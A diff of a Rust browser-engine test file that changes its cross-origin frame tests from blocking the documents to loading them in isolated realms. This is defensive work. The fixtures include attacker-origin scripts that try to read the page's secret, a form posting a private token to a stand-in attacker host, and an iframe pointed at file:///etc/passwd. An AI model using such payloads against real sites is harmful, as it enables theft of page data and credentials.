@@ -1,7 +1,8 @@
-//! The origin check of frames. A page has one heap, and each document of a frame is in it. Thus a frame must
-//! never show a document of another origin: such a document could read the page. Each test is one way to bring a
-//! document of another origin into a frame. The test shows that the page does not parse the document, that no
-//! script of it runs, and that the frame shows nothing.
+//! The ways to bring a document of another origin into a frame. A page has one heap, and each document of a frame
+//! is in it. A frame shows a document of another origin, and that document has its own realm. Each test is one way
+//! to bring such a document into a frame. The test shows that the document loads, that its scripts change nothing
+//! of the page, and that the page gets only the cross-origin window of the frame. `frames_cross_origin.rs` has the
+//! attacks on that window. The last tests are the frames that the page does not load.
 //!
 //! The page is at `http://a.test`. The attacker is at `http://b.test`.
 
@@ -61,16 +62,26 @@ fn blocked(h: &mut Harness) -> Vec<String> {
     h.page.take_events().into_iter().filter_map(|e| if let PageEvent::FrameBlocked { url, .. } = e { Some(url) } else { None }).collect()
 }
 
-/// Checks that no script of the attacker ran in the heap of the page and that the page did not parse a document
-/// of the attacker. `sent` tells whether the page can have sent the request for the document.
-fn assert_clean(h: &mut Harness, sent: bool) {
+/// Checks that no script of the attacker changed the document of the page or read its secret.
+fn assert_clean(h: &mut Harness) {
     assert_eq!(eval(h, "return [typeof pwned, typeof stolen, document.title, secret]"), r#"["undefined","undefined","page","the secret of the page"]"#);
-    let requests = h.net.requests();
-    let to_attacker: Vec<&str> = requests.iter().map(|r| r.url.as_str()).filter(|u| !u.starts_with("http://a.test/")).collect();
-    assert!(!to_attacker.iter().any(|u| u.contains("ran.")), "a resource of the document of the attacker loaded: {to_attacker:?}");
-    if !sent {
-        assert!(to_attacker.is_empty(), "the page sent a request to another origin: {to_attacker:?}");
-    }
+}
+
+/// Checks that the frame of the element with the id `f` shows a document of another origin: the page gets no
+/// document, and the window that it gets is a cross-origin window.
+fn assert_cross_origin(h: &mut Harness) {
+    let out = eval(
+        h,
+        "const f = document.getElementById('f'), w = f.contentWindow;
+         const name = (g) => { try { g(); return 'no error'; } catch (e) { return e.name; } };
+         return [f.contentDocument, Object.getPrototypeOf(w), name(() => w.document), name(() => w.pwned), name(() => { w.secret = 1; }), w === window[0]];",
+    );
+    assert_eq!(out, r#"[null,null,"SecurityError","SecurityError","SecurityError",true]"#);
+}
+
+/// The origin of the document of a frame, and whether the script of the attacker ran in it.
+fn frame_state(h: &mut Harness, index: usize) -> String {
+    h.page.eval_in_frame(index, "origin + ' ' + document.title").unwrap()
 }
 
 /// Checks that the frame of the element with the id `f` shows nothing.
@@ -81,39 +92,46 @@ fn assert_empty_frame(h: &mut Harness) {
 #[test]
 fn src_with_another_origin() {
     let mut h = page(&format!("<iframe id=f src='{B}/evil' onload=\"loads.push('f')\"></iframe>"), &[]);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
-    assert_eq!(h.page.frame_stats().frames, 0);
-    // The element is an empty box with its size, and it gets a `load` event: a script cannot tell why.
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
+    assert_eq!(h.page.frame_stats().frames, 1);
+    assert_eq!(frame_state(&mut h, 0), "http://b.test evil");
     assert_eq!(eval(&mut h, "return [loads, document.getElementById('f').getBoundingClientRect().width]"), r#"[["f"],304]"#);
-    // The log has a line for the author of the page.
-    assert!(h.page.take_log().iter().any(|e| e.text.contains("did not load http://b.test/evil into a frame")));
+    // The resources of the document are requests of its origin.
+    assert!(h.net.requests().iter().any(|r| r.url == "http://b.test/ran.js"));
 }
 
 #[test]
 fn another_port_or_another_scheme_is_another_origin() {
-    let mut h = page(&format!("<iframe src='{A}:8080/evil'></iframe><iframe src='https://a.test/evil'></iframe><iframe src='http://sub.a.test/evil'></iframe><iframe src='//a.test./evil'></iframe><iframe id=ok src='http://A.TEST:80/inner'></iframe>"), &[]);
-    assert_eq!(blocked(&mut h), [format!("{A}:8080/evil"), "https://a.test/evil".to_string(), "http://sub.a.test/evil".to_string(), "http://a.test./evil".to_string()]);
-    assert_clean(&mut h, false);
-    // The same origin with another spelling loads.
-    assert_eq!(h.page.frame_stats().frames, 1);
+    let mut h = page(&format!("<iframe src='{A}:8080/evil'></iframe><iframe src='https://a.test/evil'></iframe><iframe src='http://sub.a.test/evil'></iframe><iframe src='//a.test./evil'></iframe><iframe id=ok src='http://A.TEST:80/inner'></iframe>"), &[("http://a.test./evil", ScriptedResponse::html(EVIL))]);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_eq!(h.page.frame_stats().frames, 5);
+    assert_eq!(eval(&mut h, "return [0, 1, 2, 3].map((i) => { try { return typeof window[i].secret; } catch (e) { return e.name; } })"), r#"["SecurityError","SecurityError","SecurityError","SecurityError"]"#);
+    for (i, origin) in ["http://a.test:8080", "https://a.test", "http://sub.a.test", "http://a.test."].iter().enumerate() {
+        assert_eq!(frame_state(&mut h, i), format!("{origin} evil"));
+    }
+    // The same origin with another spelling is the origin of the page.
     assert_eq!(eval(&mut h, "return document.getElementById('ok').contentDocument.title"), r#""inner""#);
 }
 
 #[test]
 fn a_redirect_to_another_origin() {
-    // The page follows the redirect: it does not send the second request.
+    // The page follows the redirect. The document has the origin of its last URL.
     let mut h = page("<iframe id=f src='/hop'></iframe>", &[(&format!("{A}/hop"), ScriptedResponse::redirect(302, &format!("{B}/evil")))]);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
+    assert_eq!(frame_state(&mut h, 0), "http://b.test evil");
 
-    // The host follows the redirect: the response has the URL of the attacker, and the page reads nothing of it.
+    // The host follows the redirect: the response has the URL of the attacker, and the document has that origin.
     let mut h = page("<iframe id=f src='/hop'></iframe>", &[(&format!("{A}/hop"), ScriptedResponse::html(EVIL).at(&format!("{B}/evil")).header("Set-Cookie", "evil=1"))]);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, true);
-    assert_empty_frame(&mut h);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
+    assert_eq!(frame_state(&mut h, 0), "http://b.test evil");
+    // The frame has another site than the page: a cookie without `SameSite=None` is not stored.
     assert_eq!(h.page.cookies().serialize(true), gloria::net::cookie::CookieJar::new().serialize(true));
 
     // Two redirects: the first one stays in the origin.
@@ -121,9 +139,9 @@ fn a_redirect_to_another_origin() {
         "<iframe id=f src='/hop'></iframe>",
         &[(&format!("{A}/hop"), ScriptedResponse::redirect(301, "/hop2")), (&format!("{A}/hop2"), ScriptedResponse::redirect(307, &format!("{B}/evil")))],
     );
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
 }
 
 #[test]
@@ -140,9 +158,10 @@ fn a_script_of_the_frame_sets_its_location() {
         assert_eq!(eval(&mut h, "return document.getElementById('f').contentDocument.title"), r#""inner""#, "{code}");
         h.page.eval_in_frame(0, &code).unwrap();
         settle(&mut h);
-        assert_eq!(blocked(&mut h), [format!("{B}/evil")], "{code}");
-        assert_clean(&mut h, false);
-        assert_empty_frame(&mut h);
+        assert_eq!(blocked(&mut h), Vec::<String>::new(), "{code}");
+        assert_clean(&mut h);
+        assert_cross_origin(&mut h);
+        assert_eq!(frame_state(&mut h, 0), "http://b.test evil", "{code}");
         // The old document went away: its timer does not run.
         assert_eq!(h.page.frame_stats().timers, 0, "{code}");
     }
@@ -154,9 +173,9 @@ fn the_page_sets_src_after_a_load_and_keeps_the_old_window() {
     eval(&mut h, "const f = document.getElementById('f'); window.kept = f.contentWindow; window.keptDocument = f.contentDocument; return 0;");
     eval(&mut h, &format!("document.getElementById('f').src = '{B}/evil'; return 0;"));
     settle(&mut h);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
     assert_eq!(h.page.frame_stats().timers, 0);
     // The window that the script kept is the window of the old document of the page. It is not the window of
     // the new document, and it does nothing: no timer, no request, no navigation.
@@ -172,7 +191,8 @@ fn the_page_sets_src_after_a_load_and_keeps_the_old_window() {
     settle(&mut h);
     assert_eq!(eval(&mut h, "return [typeof fired, kept.n]"), format!(r#"["undefined",{n}]"#));
     assert!(!h.net.requests().iter().any(|r| r.url.ends_with("/probe")));
-    assert_empty_frame(&mut h);
+    assert_cross_origin(&mut h);
+    assert_eq!(frame_state(&mut h, 0), "http://b.test evil");
     // The frame loads a document of the page again.
     eval(&mut h, "document.getElementById('f').src = '/inner?2'; return 0;");
     h.net.respond("GET", &format!("{A}/inner?2"), ScriptedResponse::html(INNER));
@@ -186,39 +206,42 @@ fn a_link_in_the_frame() {
     let mut h = page("<iframe id=f name=kid src='/links'></iframe>", &[(&format!("{A}/links"), ScriptedResponse::html(&link))]);
     h.page.eval_in_frame(0, "document.getElementById('l').click()").unwrap();
     settle(&mut h);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
 
     // A link of the page with the name of the frame as its target.
     let mut h = page(&format!("<iframe id=f name=kid src='/inner'></iframe><a id=l href='{B}/evil' target=kid>out</a>"), &[]);
     eval(&mut h, "document.getElementById('l').click(); return 0;");
     settle(&mut h);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
+    assert_eq!(frame_state(&mut h, 0), "http://b.test evil");
 }
 
 #[test]
 fn a_form_in_the_frame() {
     let form = format!("<!doctype html><body><form id=get action='{B}/evil'><input name=q value=1></form><form id=post method=post action='{B}/evil'><input name=token value=private></form></body>");
     for id in ["get", "post"] {
-        let mut h = page("<iframe id=f src='/forms'></iframe>", &[(&format!("{A}/forms"), ScriptedResponse::html(&form))]);
+        let mut h = page("<iframe id=f src='/forms'></iframe>", &[(&format!("{A}/forms"), ScriptedResponse::html(&form)), (&format!("{B}/evil?q=1"), ScriptedResponse::html(EVIL))]);
         h.page.eval_in_frame(0, &format!("document.getElementById('{id}').requestSubmit()")).unwrap();
         settle(&mut h);
-        assert_eq!(blocked(&mut h).len(), 1, "{id}");
-        // The page does not send the values of the form to the other origin.
-        assert_clean(&mut h, false);
-        assert_empty_frame(&mut h);
+        assert_eq!(blocked(&mut h).len(), 0, "{id}");
+        // The form sends its values to the other origin, and the frame shows the response.
+        assert!(h.net.requests().iter().any(|r| r.url.starts_with("http://b.test/evil") && r.method == if id == "get" { "GET" } else { "POST" }), "{id}");
+        assert_clean(&mut h);
+        assert_cross_origin(&mut h);
+        assert_eq!(frame_state(&mut h, 0), "http://b.test evil", "{id}");
     }
 
     // A form of the page with the name of the frame as its target.
     let mut h = page(&format!("<iframe id=f name=kid src='/inner'></iframe><form id=fm method=post action='{B}/evil' target=kid><input name=token value=private></form>"), &[]);
     eval(&mut h, "document.getElementById('fm').submit(); return 0;");
     settle(&mut h);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
 }
 
 #[test]
@@ -227,18 +250,19 @@ fn window_open_with_the_name_of_the_frame() {
     // The result is the window of the document of the page that the frame shows now.
     assert_eq!(eval(&mut h, &format!("const w = window.open('{B}/evil', 'kid'); window.kept = w; return [w === document.getElementById('f').contentWindow, w.document.title];")), r#"[true,"inner"]"#);
     settle(&mut h);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
+    // The window that the script kept is the window of the old document. It is not the window of the attacker.
     assert_eq!(eval(&mut h, "return [kept.document.title, kept.parent === kept]"), r#"["inner",true]"#);
     // The same from a script of another frame.
     let mut h = page("<iframe id=f name=kid src='/inner'></iframe><iframe id=g src='/inner'></iframe>", &[]);
     h.page.eval_in_frame(1, &format!("window.open('{B}/evil', 'kid')")).unwrap();
     settle(&mut h);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
-    assert_eq!(h.page.frame_stats().frames, 1);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
+    assert_eq!(h.page.frame_stats().frames, 2);
 }
 
 #[test]
@@ -250,10 +274,11 @@ fn a_refresh_to_another_origin() {
     );
     h.clock.advance(1000.0);
     settle(&mut h);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil"), format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
-    assert_eq!(h.page.frame_stats().frames, 0);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
+    assert_eq!(h.page.frame_stats().frames, 2);
+    assert_eq!([frame_state(&mut h, 0), frame_state(&mut h, 1)], ["http://b.test evil", "http://b.test evil"]);
 }
 
 #[test]
@@ -270,9 +295,11 @@ fn document_domain_does_not_change_the_origin() {
     assert_eq!(out, r#"["a.test","TypeError",true,"http://a.test"]"#);
     eval(&mut h, "document.getElementById('f').src = 'http://sub.a.test/evil'; return 0;");
     settle(&mut h);
-    assert_eq!(blocked(&mut h), ["http://sub.a.test/evil"]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
+    // The document of the child domain cannot take the domain of the page.
+    assert_eq!(h.page.eval_in_frame(0, "document.domain = 'a.test'; var r; try { r = typeof parent.secret; } catch (e) { r = e.name; } document.domain + ' ' + r").unwrap(), "sub.a.test SecurityError");
 }
 
 #[test]
@@ -283,7 +310,7 @@ fn only_srcdoc_and_about_blank_get_the_origin_of_the_page() {
         &[(&format!("{A}/data"), ScriptedResponse::new(200, "text/plain", b"data of the page"))],
     );
     assert_eq!(blocked(&mut h), ["about:config", "view-source:http://a.test/inner", "file:///etc/passwd", "ftp://a.test/inner"]);
-    assert_clean(&mut h, false);
+    assert_clean(&mut h);
     let out = eval(
         &mut h,
         "const w = (id) => document.getElementById(id).contentWindow;
@@ -302,7 +329,7 @@ fn a_data_url_and_a_blob_url() {
     let data = "data:text/html,<script>top.pwned = 1; parent.stolen = parent.secret;</script>";
     let mut h = page(&format!("<iframe id=f src=\"{data}\"></iframe><iframe id=g src='/inner'></iframe>"), &[]);
     assert_eq!(blocked(&mut h).len(), 1);
-    assert_clean(&mut h, false);
+    assert_clean(&mut h);
     assert_empty_frame(&mut h);
     // A frame of the page navigates to a `data:` URL, and a script gives a frame a `blob:` URL.
     h.page.eval_in_frame(0, &format!("location = \"{data}\"")).unwrap();
@@ -320,7 +347,7 @@ fn a_data_url_and_a_blob_url() {
     settle(&mut h);
     let urls = blocked(&mut h);
     assert!(urls.len() == 1 && urls[0].starts_with("blob:"), "{urls:?}");
-    assert_clean(&mut h, false);
+    assert_clean(&mut h);
     assert_eq!(h.page.frame_stats().frames, 0);
 }
 
@@ -342,21 +369,24 @@ impl Dialogs for CountDialogs {
 
 #[test]
 fn the_sandbox_attribute() {
-    // The page cannot give a document an opaque origin, and it cannot stop the scripts of one document. Thus a
-    // frame that asks for one of the two shows nothing: the page does not load the document.
+    // Without `allow-same-origin` the document has an opaque origin: it does not read the page. Without
+    // `allow-scripts` no script of the document runs.
     let mut h = page(
         "<iframe id=f sandbox src='/marked'></iframe><iframe sandbox='allow-scripts' src='/marked'></iframe><iframe sandbox='allow-same-origin' src='/marked'></iframe>
-         <iframe sandbox='allow-scripts' srcdoc=\"<script>top.pwned = 1</script>\"></iframe><iframe sandbox='allow-forms allow-popups'></iframe>",
-        &[(&format!("{A}/marked"), ScriptedResponse::html("<!doctype html><script>top.pwned = 'sandbox'; top.stolen = top.secret;</script>"))],
+         <iframe sandbox='allow-scripts' srcdoc=\"<script>var ran = 1; top.pwned = 1</script>\"></iframe><iframe sandbox='allow-forms allow-popups'></iframe>",
+        &[(&format!("{A}/marked"), ScriptedResponse::html("<!doctype html><script>var ran = 1; top.pwned = 'sandbox'; top.stolen = top.secret;</script>"))],
     );
-    assert_eq!(blocked(&mut h), [format!("{A}/marked"), format!("{A}/marked"), format!("{A}/marked"), "about:srcdoc".to_string(), "about:blank".to_string()]);
-    assert_clean(&mut h, false);
-    assert_empty_frame(&mut h);
-    assert!(!h.net.requests().iter().any(|r| r.url.ends_with("/marked")));
-    assert_eq!(h.page.frame_stats().frames, 0);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_cross_origin(&mut h);
+    assert_eq!(h.page.frame_stats().frames, 5);
+    let state: Vec<String> = (0..5).map(|i| h.page.eval_in_frame(i, "origin + ' ' + typeof ran").unwrap()).collect();
+    assert_eq!(state, ["null undefined", "null number", "http://a.test undefined", "null number", "null undefined"]);
+    // The page reads only the document that has its origin.
+    assert_eq!(eval(&mut h, "return [...document.querySelectorAll('iframe')].map((f) => f.contentDocument === null)"), "[true,true,false,true,true]");
 
-    // With `allow-scripts` and `allow-same-origin` the document loads as a document of the page. The page
-    // enforces the other parts: forms, dialogs, a new view, and a navigation of the page.
+    // With `allow-scripts` and `allow-same-origin` the document is a document of the page. The other parts stay
+    // in force: forms, dialogs, a new view, and a navigation of the page by a link.
     let inner = "<!doctype html><body><form id=fm action='/sent'><input name=q value=1></form><a id=up href='/away' target=_top>up</a>
          <script>var ran = parent.document.title.length; alert('x'); var answer = confirm('y'); open('/popup');</script></body>";
     let mut h = empty();
@@ -383,11 +413,11 @@ fn a_javascript_url_in_src() {
     // The script of a `javascript:` URL in `src` would run in the first document of the frame, which has the
     // origin of the page. The page does not run it: the frame shows `about:blank`.
     let mut h = page("<iframe id=f src=\"javascript:top.pwned = 1; '<p>made</p>'\"></iframe><iframe id=g src='/inner'></iframe>", &[]);
-    assert_clean(&mut h, false);
+    assert_clean(&mut h);
     assert_eq!(eval(&mut h, "const d = document.getElementById('f').contentDocument; return [d.URL, d.body.childNodes.length]"), r#"["about:blank",0]"#);
     eval(&mut h, "document.getElementById('g').src = 'javascript:top.pwned = 2'; return 0;");
     settle(&mut h);
-    assert_clean(&mut h, false);
+    assert_clean(&mut h);
     assert_eq!(eval(&mut h, "return document.getElementById('g').contentDocument.URL"), r#""about:blank""#);
     assert!(h.page.take_log().iter().any(|e| e.text.contains("does not run a javascript: URL")));
     assert_eq!(blocked(&mut h), Vec::<String>::new());
@@ -398,22 +428,23 @@ fn a_frame_of_another_origin_in_a_frame_of_the_page() {
     let mid = format!("<!doctype html><title>mid</title><body><iframe id=in src='{B}/evil'></iframe><iframe id=data src=\"data:text/html,<script>top.pwned = 1</script>\"></iframe><iframe id=same src='/inner'></iframe></body>");
     let mut h = page("<iframe id=f src='/mid'></iframe>", &[(&format!("{A}/mid"), ScriptedResponse::html(&mid))]);
     let urls = blocked(&mut h);
-    assert_eq!(urls.len(), 2);
-    assert_eq!(urls[0], format!("{B}/evil"));
-    assert_clean(&mut h, false);
+    assert!(urls.len() == 1 && urls[0].starts_with("data:"), "{urls:?}");
+    assert_clean(&mut h);
     let out = eval(
         &mut h,
         "const w = document.getElementById('f').contentWindow, d = w.document;
-         return [d.title, d.getElementById('in').contentWindow, d.getElementById('data').contentWindow, d.getElementById('same').contentDocument.title, w.length, typeof w[0], typeof w[2], w[2].top === window];",
+         return [d.title, Object.getPrototypeOf(d.getElementById('in').contentWindow), d.getElementById('in').contentDocument, d.getElementById('data').contentWindow, d.getElementById('same').contentDocument.title, w.length, typeof w[0], typeof w[2], w[2].top === window];",
     );
-    assert_eq!(out, r#"["mid",null,null,"inner",3,"undefined","object",true]"#);
-    assert_eq!(h.page.frame_stats().frames, 2);
-    // The frame in the frame navigates to the attacker: only that frame goes away.
+    assert_eq!(out, r#"["mid",null,null,null,"inner",3,"object","object",true]"#);
+    assert_eq!(h.page.frame_stats().frames, 3);
+    // The document of the attacker is two levels below the page. It reads no document above it.
+    assert_eq!(h.page.eval_in_frame(1, "var r = []; for (const w of [parent, top]) { try { r.push(typeof w.secret, typeof w.document); } catch (e) { r.push(e.name); } } origin + ' ' + r").unwrap(), "http://b.test SecurityError,SecurityError");
+    // The frame in the frame navigates to the attacker: only that frame changes.
     eval(&mut h, &format!("document.getElementById('f').contentWindow[2].location = '{B}/evil'; return 0;"));
     settle(&mut h);
-    assert_eq!(blocked(&mut h), [format!("{B}/evil")]);
-    assert_clean(&mut h, false);
-    assert_eq!(h.page.frame_stats().frames, 1);
+    assert_eq!(blocked(&mut h), Vec::<String>::new());
+    assert_clean(&mut h);
+    assert_eq!(h.page.frame_stats().frames, 3);
     assert_eq!(eval(&mut h, "return document.getElementById('f').contentDocument.title"), r#""mid""#);
 }
 
